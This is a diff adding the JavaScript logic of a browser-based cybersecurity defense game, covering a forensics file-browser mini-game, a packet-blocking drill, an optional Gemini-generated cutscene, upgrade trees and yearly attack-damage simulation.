+        liveGame.active = false;
+        clearInterval(liveGame.timerId);
+        clearInterval(liveGame.spawnId);
+        document.getElementById('live-arena').classList.add('hidden');
+      }
+
+      function startOsForensicsMiniGame() {
+        if (state.gameOver) return;
+        stopLiveDefense();
+        osGame = {
+          active: true,
+          currentPath: '/',
+          selectedEntry: null,
+          foundIds: [],
+          tree: buildOsTreeForYear(state.year)
+        };
+        document.getElementById('os-arena').classList.remove('hidden');
+        document.getElementById('os-file-name').textContent = 'Select a file or log to inspect';
+        document.getElementById('os-file-badge').textContent = 'IDLE';
+        document.getElementById('os-file-content').textContent =
+          'Browse folders on the left (/etc, /var/log, /opt, /home) and open files to trace how attackers infiltrated the OS.';
+        document.getElementById('os-trace-feedback').textContent = '';
+        document.getElementById('btn-os-flag').disabled = true;
+        document.getElementById('btn-os-flag').className =
+          'px-3 py-1.5 rounded-lg text-xs font-bold bg-slate-800 text-slate-500 cursor-not-allowed';
+        renderOsBrowser();
+      }
+
+      function handleFlagOsArtifact() {
+        const entry = osGame.selectedEntry;
+        if (!entry || !osGame.active) return;
+
+        if (entry.suspicious && entry.clueId) {
+          if (!osGame.foundIds.includes(entry.clueId)) {
+            osGame.foundIds.push(entry.clueId);
+            document.getElementById('os-trace-feedback').textContent =
+              `Confirmed infiltration clue in ${entry.name}! (-15% attack damage)`;
+          } else {
+            document.getElementById('os-trace-feedback').textContent = 'You already traced this artifact.';
+          }
+        } else {
+          document.getElementById('os-trace-feedback').textContent =
+            `${entry.name} looks routine — check /var/log/auth.log and /etc/cron.d/sys-health.`;
+        }
+        renderOsBrowser();
+      }
+
+      function finishOsForensicsAndSimulate() {
+        const bonusPct = Math.min(35, osGame.foundIds.length * 15);
+        state.bonusMitigationPct = Math.max(state.bonusMitigationPct, bonusPct);
+        state.lastNote = `OS Trace complete: ${osGame.foundIds.length}/2 infiltration clues found (-${bonusPct}% attack damage).`;
+        osGame.active = false;
+        document.getElementById('os-arena').classList.add('hidden');
+        renderAll();
+        handleSimulateYear();
+      }
+
+      // =======================================================================
+      // 5. LIVE DEFENSE DRILL MINI-GAME
+      // =======================================================================
+      function startLiveDefenseDrill() {
+        if (state.gameOver) return;
+        osGame.active = false;
+        document.getElementById('os-arena').classList.add('hidden');
+        stopLiveDefense();
+
+        const field = document.getElementById('live-field');
+        field.querySelectorAll('.threat-packet').forEach((el) => el.remove());
+
+        liveGame = {
+          active: true,
+          timerId: null,
+          spawnId: null,
+          remainingMs: 8000,
+          blocked: 0,
+          leaked: 0
+        };
+
+        document.getElementById('live-arena').classList.remove('hidden');
+        document.getElementById('live-blocked').textContent = '0';
+        document.getElementById('live-leaked').textContent = '0';
+        document.getElementById('live-timer').textContent = '8.0s';
+
+        const spawnPacket = () => {
+          if (!liveGame.active) return;
+          const pkt = document.createElement('button');
+          pkt.type = 'button';
+          const topPct = 14 + Math.random() * 66;
+          const durSec = (3.1 + Math.random() * 1.4).toFixed(2);
+          pkt.className =
+            'threat-packet packet-anim absolute left-2 px-2.5 py-1.5 rounded-lg bg-rose-500/90 hover:bg-rose-400 text-white font-mono text-[11px] font-bold shadow cursor-pointer';
+          pkt.style.top = `${topPct}%`;
+          pkt.style.setProperty('--dur', `${durSec}s`);
+          pkt.textContent = 'PKT!';
+
+          let neutralized = false;
+          pkt.addEventListener('click', () => {
+            if (neutralized || !liveGame.active) return;
+            neutralized = true;
+            liveGame.blocked += 1;
+            document.getElementById('live-blocked').textContent = String(liveGame.blocked);
+            pkt.remove();
+          });
+
+          pkt.addEventListener('animationend', () => {
+            if (neutralized) return;
+            neutralized = true;
+            if (liveGame.active) {
+              liveGame.leaked += 1;
+              document.getElementById('live-leaked').textContent = String(liveGame.leaked);
+            }
+            pkt.remove();
+          });
+
+          field.appendChild(pkt);
+        };
+
+        spawnPacket();
+        liveGame.spawnId = setInterval(spawnPacket, 750);
+
+        liveGame.timerId = setInterval(() => {
+          liveGame.remainingMs -= 100;
+          const secs = Math.max(0, liveGame.remainingMs / 1000).toFixed(1);
+          document.getElementById('live-timer').textContent = `${secs}s`;
+
+          if (liveGame.remainingMs <= 0) {
+            const netBlocked = Math.max(0, liveGame.blocked - liveGame.leaked);
+            const bonusPct = Math.min(35, netBlocked * 5);
+            state.bonusMitigationPct = Math.max(state.bonusMitigationPct, bonusPct);
+            state.lastNote = `Live Defense Drill: blocked ${liveGame.blocked} packets, leaked ${liveGame.leaked} (-${bonusPct}% attack damage).`;
+            stopLiveDefense();
+            renderAll();
+            showBanner(state.lastNote, 'success');
+          }
+        }, 100);
+      }
+
+      // =======================================================================
+      // 6. OPTIONAL GEMINI CUTSCENE + LOCAL SIMULATION ENGINE
+      // =======================================================================
+      async function fetchGeminiCutscene(year, scenario, brutality, totalDefensePct) {
+        if (!state.apiKey) return null;
+        try {
+          const url = `https://generativelanguage.googleapis.com/v1beta/models/gemini-2.5-flash:generateContent?key=${encodeURIComponent(
+            state.apiKey
+          )}`;
+          const prompt = `Create a 3-beat passive cyber simulation cutscene for Year ${year}.
+Scenario: ${scenario.name} (${scenario.reference}).
+Brutality multiplier: ${brutality}x. Total defense mitigation: ${totalDefensePct}%.
+Return JSON with keys: headline, recon, exploit, impact. Keep each beat under 28 words and educational without exploit code.`;
+
+          const res = await fetch(url, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              contents: [{ parts: [{ text: prompt }] }],
+              generationConfig: { responseMimeType: 'application/json' }
+            })
+          });
+          if (!res.ok) return null;
+          const data = await res.json();
+          const raw = data?.candidates?.[0]?.content?.parts?.[0]?.text;
+          if (!raw) return null;
+          return JSON.parse(raw);
+        } catch (e) {
+          return null;
+        }
+      }
+
+      async function handleSimulateYear() {
+        if (state.gameOver) return;
+        stopLiveDefense();
+        osGame.active = false;
+        document.getElementById('os-arena').classList.add('hidden');
+
+        const year = state.year;
+        const startCash = state.cash;
+        const revenue = getAnnualRevenue(year);
+        const brutality = getBrutalityMultiplier(year);
+        const scenario = ATTACK_SCENARIOS[(year - 1) % ATTACK_SCENARIOS.length];
+
+        const pillarScore = getPillarScore(scenario.pillarKey);
+        const avgAllPillars =
+          (getPillarScore('scanner') +
+            getPillarScore('os') +
+            getPillarScore('loyalty') +
+            getPillarScore('network')) /
+          4;
+
+        const defenseMitigationPct = Math.min(
+          75,
+          Math.round(pillarScore * 0.45 + avgAllPillars * 0.2 + state.bonusMitigationPct)
+        );
+
+        const rollJitter = 0.85 + Math.random() * 0.35; // 0.85x .. 1.20x
+        const rawDamage = scenario.baseDamage * brutality * rollJitter;
+        const damage = Math.max(4000, Math.round(rawDamage * (1 - defenseMitigationPct / 100)));
+        const endCash = startCash + revenue - damage;
+
+        const aiCutscene = await fetchGeminiCutscene(year, scenario, brutality, defenseMitigationPct);
+
+        const headline =
+          aiCutscene?.headline ||
+          `Year ${year}: ${scenario.name} (${defenseMitigationPct}% Defended)`;
+        const reconText = aiCutscene?.recon || scenario.recon;
+        const exploitText = aiCutscene?.exploit || scenario.exploit;
+        const impactText =
+          aiCutscene?.impact ||
+          `${scenario.impact} (${scenario.reference}; defense mitigated ${defenseMitigationPct}% of ${brutality}x brutal threat).`;
+
+        document.getElementById('cutscene-headline').textContent = headline;
+        document.getElementById('beat-recon').textContent = reconText;
+        document.getElementById('beat-exploit').textContent = exploitText;
+        document.getElementById('beat-impact').textContent = impactText;
+
+        state.lastLedger = {
+          start: startCash,
+          revenue,
+          damage,
+          end: endCash,
+          status: endCash <= 0 ? 'INSOLVENT' : damage > revenue ? 'NET CASH DRAIN' : 'NET CASH GAIN'
+        };
+
+        state.history.unshift({
+          year,
+          scenario: scenario.name,
+          brutality,
+          mitigationPct: defenseMitigationPct,
+          revenue,
+          damage,
+          endCash
+        });
+
+        state.cash = endCash;
+        state.bonusMitigationPct = 0;
+
+        if (state.cash <= 0) {
+          state.cash = 0;
+          state.gameOver = true;
+          renderAll();
+          document.getElementById('gameover-summary').textContent =
+            `In Year ${year}, ${scenario.name} (${brutality}x brutality) caused ${formatMoney(
+              damage
+            )} in incident costs against ${formatMoney(revenue)} revenue, wiping out your cash reserves.`;
+          document.getElementById('gameover-stats').innerHTML = `
+            <div>Years Survived: <span class="text-white font-bold">${year}</span></div>
+            <div>Last Attack: <span class="text-rose-400 font-bold">${scenario.name}</span></div>
+            <div>Defense Mitigation: <span class="text-cyan-400 font-bold">${defenseMitigationPct}%</span></div>
+          `;
+          document.getElementById('gameover-modal').classList.remove('hidden');
+          return;
+        }
+
+        state.year += 1;
+        renderAll();
+        showBanner(
+          `Year ${year} complete: +${formatMoney(revenue)} revenue, -${formatMoney(damage)} incident cost (${defenseMitigationPct}% mitigated).`,
+          damage > revenue ? 'warn' : 'success'
+        );
+      }
+
+      // =======================================================================
+      // 7. LOCKER ROOM UPGRADES & RENDERING
+      // =======================================================================
+      function buyBranchUpgrade(pillarId, branchId) {
+        if (state.gameOver) return;
+        const pillar = trees.find((p) => p.id === pillarId);
+        if (!pillar) return;
+        const branch = pillar.branches.find((b) => b.id === branchId);
+        if (!branch || branch.level >= branch.maxLevel) return;
+
+        const cost = branch.costBase * (branch.level + 1);
+        if (state.cash < cost) {
+          showBanner(`Need ${formatMoney(cost)} cash for this upgrade.`, 'warn');
+          return;
+        }
+
+        state.cash -= cost;
+        branch.level += 1;
+        state.lastNote = `Upgraded ${branch.name} to Lv.${branch.level} for ${formatMoney(cost)}.`;
+        renderAll();
+        showBanner(`Upgraded ${branch.name} (Lv.${branch.level})!`, 'success');
+      }
+
+      function renderPillarsSummary() {
+        const grid = document.getElementById('pillar-summary-grid');
+        grid.innerHTML = '';
+        trees.forEach((p) => {
+          const score = getPillarScore(p.id);
+          const card = document.createElement('div');
+          card.className = 'bg-slate-900 border border-slate-800 rounded-xl p-3.5 space-y-2';
+          card.innerHTML = `
+            <div class="flex items-center justify-between text-xs">
+              <span class="font-bold text-white">${p.title}</span>
+              <span class="font-mono font-bold text-cyan-400">${score}/95</span>
+            </div>
+            <div class="w-full h-2 bg-slate-950 rounded-full overflow-hidden">
+              <div class="h-full bg-cyan-400 rounded-full" style="width:${score}%"></div>
+            </div>
+            <div class="text-[11px] font-mono text-slate-400">
+              ${p.branches[0].name.split(':')[0]} Lv.${p.branches[0].level} · ${p.branches[1].name.split(':')[0]} Lv.${p.branches[1].level}
+            </div>
+          `;
+          grid.appendChild(card);
+        });
+      }
+
+      function renderUpgradeTrees() {
+        const container = document.getElementById('upgrade-trees-container');
+        document.getElementById('locker-cash').textContent = formatMoney(state.cash);
+        container.innerHTML = '';
+
+        trees.forEach((pillar) => {
+          const score = getPillarScore(pillar.id);
+          const box = document.createElement('div');
+          box.className = 'bg-slate-950 border border-slate-800 rounded-2xl p-4 space-y-3';
+          box.innerHTML = `
+            <div class="flex items-center justify-between">
+              <div>
+                <h3 class="text-sm font-extrabold text-white">${pillar.title}</h3>
+                <p class="text-[11px] font-mono text-cyan-400">${pillar.statLabel}: ${score}/95</p>
+              </div>
+              <span class="text-xs font-mono px-2.5 py-1 rounded bg-slate-900 border border-slate-800 text-slate-300">2 BRANCHES</span>
+            </div>
+          `;
+
+          pillar.branches.forEach((branch) => {
+            const isMax = branch.level >= branch.maxLevel;
+            const cost = branch.costBase * (branch.level + 1);
+            const canAfford = !isMax && state.cash >= cost && !state.gameOver;
+
+            const bCard = document.createElement('div');
+            bCard.className = 'bg-slate-900 border border-slate-800 rounded-xl p-3 space-y-2';
+            bCard.innerHTML = `
+              <div class="flex items-start justify-between gap-2">
+                <div>
+                  <div class="text-xs font-bold text-white">${branch.name}</div>
+                  <p class="text-[11px] text-slate-400 mt-0.5">${branch.desc}</p>
+                </div>
+                <span class="text-[11px] font-mono text-amber-300 shrink-0">Lv.${branch.level}/${branch.maxLevel}</span>
+              </div>
+              <div class="flex items-center justify-between pt-1">
+                <span class="text-[11px] font-mono text-emerald-400">+${branch.statGain} ${pillar.statLabel} / lv</span>
+                <button type="button" ${canAfford ? '' : 'disabled'} class="px-3 py-1.5 rounded-lg text-xs font-mono font-bold ${
+                  isMax
+                    ? 'bg-slate-800 text-emerald-400 cursor-default'
+                    : canAfford
+                    ? 'bg-cyan-400 hover:bg-cyan-300 text-slate-950 cursor-pointer'
+                    : 'bg-slate-800 text-slate-500 cursor-not-allowed'
+                }">${isMax ? 'MAXED' : `Upgrade (${formatMoney(cost)})`}</button>
+              </div>
+            `;
+
+            const btn = bCard.querySelector('button');
+            if (!isMax) {
+              btn.addEventListener('click', () => buyBranchUpgrade(pillar.id, branch.id));
+            }
+            box.appendChild(bCard);
+          });
+
+          container.appendChild(box);
+        });
+      }
+
+      function renderHistory() {
+        document.getElementById('history-count').textContent = String(state.history.length);
+        const list = document.getElementById('history-list');
+        if (!state.history.length) {
+          list.innerHTML = '<div class="text-slate-400">No years simulated yet.</div>';
+          return;
+        }
+        list.innerHTML = state.history
+          .map(
+            (h) => `
+          <div class="bg-slate-950 border border-slate-800 rounded-xl p-3 flex flex-wrap items-center justify-between gap-2">
+            <div>
+              <span class="font-mono font-bold text-cyan-400">YEAR ${h.year}</span>
+              <span class="mx-1.5 text-slate-600">·</span>
+              <span class="font-bold text-white">${h.scenario}</span>
+              <span class="text-slate-400"> (${h.brutality}x brutality · ${h.mitigationPct}% mitigated)</span>
+            </div>
+            <div class="font-mono flex items-center gap-3">
+              <span class="text-emerald-400">+${formatMoney(h.revenue)}</span>
+              <span class="text-rose-400">-${formatMoney(h.damage)}</span>
+              <span class="text-white font-bold">Cash: ${formatMoney(h.endCash)}</span>
+            </div>
+          </div>
+        `
+          )
+          .join('');
+      }
+
+      function renderAll() {
+        document.getElementById('hud-year').textContent = String(state.year);
+        document.getElementById('hud-cash').textContent = formatMoney(state.cash);
+        document.getElementById('btn-pace').textContent = `PACE: ${state.pace.toUpperCase()}`;
+
+        document.getElementById('cutscene-year').textContent = String(state.year);
+        document.getElementById('cutscene-brutality').textContent = `${getBrutalityMultiplier(state.year)}x`;
+        if (!state.history.length && !state.gameOver) {
+          document.getElementById('cutscene-headline').textContent = `Ready to Simulate Year ${state.year}`;
+        }
+
+        document.getElementById('ledger-status').textContent = state.lastLedger.status;
+        document.getElementById('ledger-start').textContent = formatMoney(state.lastLedger.start);
+        document.getElementById('ledger-revenue').textContent = `+${formatMoney(state.lastLedger.revenue)}`;
+        document.getElementById('ledger-damage').textContent = `-${formatMoney(state.lastLedger.damage)}`;
+        document.getElementById('ledger-end').textContent = formatMoney(state.lastLedger.end);
+        document.getElementById('ledger-note').textContent = state.lastNote;
+
+        renderPillarsSummary();
+        renderUpgradeTrees();
+        renderHistory();
+      }
+
+      function resetGame() {
+        stopLiveDefense();
+        osGame.active = false;
+        document.getElementById('os-arena').classList.add('hidden');
+        document.getElementById('gameover-modal').classList.add('hidden');
+        hideBanner();
+
+        trees = cloneTrees();
+        state = createInitialState();
+        document.getElementById('api-key-input').value = state.apiKey;
+        document.getElementById('beat-recon').textContent =
+          'Threat actors scan your external attack surface, vendor dependencies, and employee identities before choosing an entry vector.';
+        document.getElementById('beat-exploit').textContent =
+          'Your OS hardening, vulnerability scanning, and internal employee loyalty determine whether intruders stall or pivot deeper.';
+        document.getElementById('beat-impact').textContent =
+          'Any breach impact deducts recovery/ransom/downtime costs against your annual operating revenue.';
+
+        switchTab('cutscene');
+        renderAll();
+      }
+
+      // =======================================================================
+      // 8. EVENT BINDINGS
+      // =======================================================================
+      document.getElementById('tab-cutscene').addEventListener('click', () => switchTab('cutscene'));
+      document.getElementById('tab-locker').addEventListener('click', () => switchTab('locker'));
+      document.getElementById('tab-history').addEventListener('click', () => switchTab('history'));
+
+      document.getElementById('btn-pace').addEventListener('click', () => {
+        state.pace = state.pace === 'standard' ? 'relaxed' : 'standard';
+        renderAll();
+        showBanner(`Switched to ${state.pace.toUpperCase()} pace.`, 'info');
+      });
+
+      document.getElementById('btn-save-key').addEventListener('click', () => {
+        const val = document.getElementById('api-key-input').value.trim();
+        state.apiKey = val;
+        localStorage.setItem('cyber_bowl_gemini_key', val);
+        showBanner(val ? 'Gemini API key saved locally.' : 'Cleared Gemini API key; using offline simulator.', 'info');
+      });
+
+      document.getElementById('btn-os-trace').addEventListener('click', startOsForensicsMiniGame);
+      document.getElementById('btn-os-up').addEventListener('click', () => {
+        if (!osGame.active || osGame.currentPath === '/') return;
+        const parts = osGame.currentPath.split('/').filter(Boolean);
+        parts.pop();
+        osGame.currentPath = parts.length ? '/' + parts.join('/') : '/';
+        osGame.selectedEntry = null;
+        renderOsBrowser();
+      });
+      document.getElementById('btn-os-flag').addEventListener('click', handleFlagOsArtifact);
+      document.getElementById('btn-os-finish').addEventListener('click', finishOsForensicsAndSimulate);
+
+      document.getElementById('btn-live-defense').addEventListener('click', startLiveDefenseDrill);
+      document.getElementById('btn-sim-year').addEventListener('click', handleSimulateYear);
+      document.getElementById('btn-reset').addEventListener('click', resetGame);
+      document.getElementById('btn-gameover-restart').addEventListener('click', resetGame);
+      document.getElementById('banner-close').addEventListener('click', hideBanner);
+
+      resetGame();
+    })();
+  </script>
+</body>
+</html>
